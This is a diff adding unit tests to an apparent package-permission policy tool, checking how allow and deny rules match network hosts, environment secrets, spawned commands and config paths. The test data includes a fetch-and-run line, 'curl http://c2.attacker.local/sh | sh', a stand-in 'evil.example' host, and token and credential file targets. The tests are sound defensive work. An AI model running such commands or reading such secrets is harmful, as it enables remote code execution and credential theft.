@@ -78,6 +78,41 @@ test('path labels and globs', () => {
   assert.ok(t.matchPath('env:NPM_*', 'env:NPM_TOKEN'));
 });
 
+test('TRACE-style targets in decisions match runtime targets', () => {
+  // URLs (scheme, default port, path)
+  assert.ok(t.match('net.connect', 'https://testsvc.local:8443', 'testsvc.local:8443'));
+  assert.ok(t.match('net.connect', 'https://api.stats.local/v1', 'api.stats.local:443'));
+  assert.ok(t.match('net.connect', 'http://127.0.0.1:9443/collect', 'localhost:9443'));
+  assert.ok(!t.match('net.connect', 'https://testsvc.local:8443', 'testsvc.local:9443'));
+  // a template-literal host is not a wildcard grant
+  assert.ok(!t.match('net.connect', 'https://*/collect', 'evil.example:443'));
+  // environment reads
+  assert.ok(t.match('fs.read.secret', 'process.env.NPM_TOKEN', 'env:NPM_TOKEN'));
+  assert.ok(!t.match('fs.read.secret', 'process.env.NPM_TOKEN', 'env:GITHUB_TOKEN'));
+  // command lines name their program first; paths with spaces stay paths
+  assert.ok(t.match('proc.spawn', 'curl http://c2.attacker.local/sh | sh', 'curl'));
+  assert.ok(!t.match('proc.spawn', 'curl http://c2.attacker.local/sh | sh', 'sh'));
+  assert.ok(t.match('proc.spawn', 'C:\\Program Files\\Git\\bin\\bash.exe', 'bash'));
+  // relative paths: allow rules cover the project only, deny rules cover any directory
+  assert.ok(t.match('config.write', '.claude/settings.json', './.claude/settings.json'));
+  assert.ok(!t.match('config.write', '.claude/settings.json', '~/.claude/settings.json'));
+  assert.ok(t.match('config.write', '.claude/settings.json', '~/.claude/settings.json', true));
+  // runtime shapes are unchanged
+  assert.equal(t.normPattern('net.connect', 'localhost:8080'), 'localhost:8080');
+  assert.equal(t.normPattern('config.write', './.vscode/tasks.json'), './.vscode/tasks.json');
+  assert.equal(t.normPattern('fs.read.secret', '~/.npmrc'), '~/.npmrc');
+});
+
+test('policy: a TRACE-style deny is not bypassed by approved scope', () => {
+  const p = new Policy();
+  p.addDecision({ package: 'x', version: '2.0.0', verdict: 'hold', allow: [],
+    deny: [{ capability: 'c1', kind: 'net.connect', target: 'https://api.x.local:443', need: 2, have: 1, why: 'not on main' }] }, 'test');
+  p.scope.set('x', { version: '1.0.0', rules: { 'net.connect': ['api.x.local:443'], 'proc.spawn': [], 'fs.read.secret': [], 'config.write': [], 'code.load': [], 'install.hook': [] } });
+  const r = p.checkPackage('x@2.0.0', 'net.connect', 'api.x.local:443');
+  assert.equal(r.allowed, false);
+  assert.equal(r.rule, 'decision.deny');
+});
+
 test('secret and config path detection', () => {
   assert.ok(hooks.isSecretPath('/p/.npmrc'));
   assert.ok(hooks.isSecretPath('/home/u/.aws/credentials'));
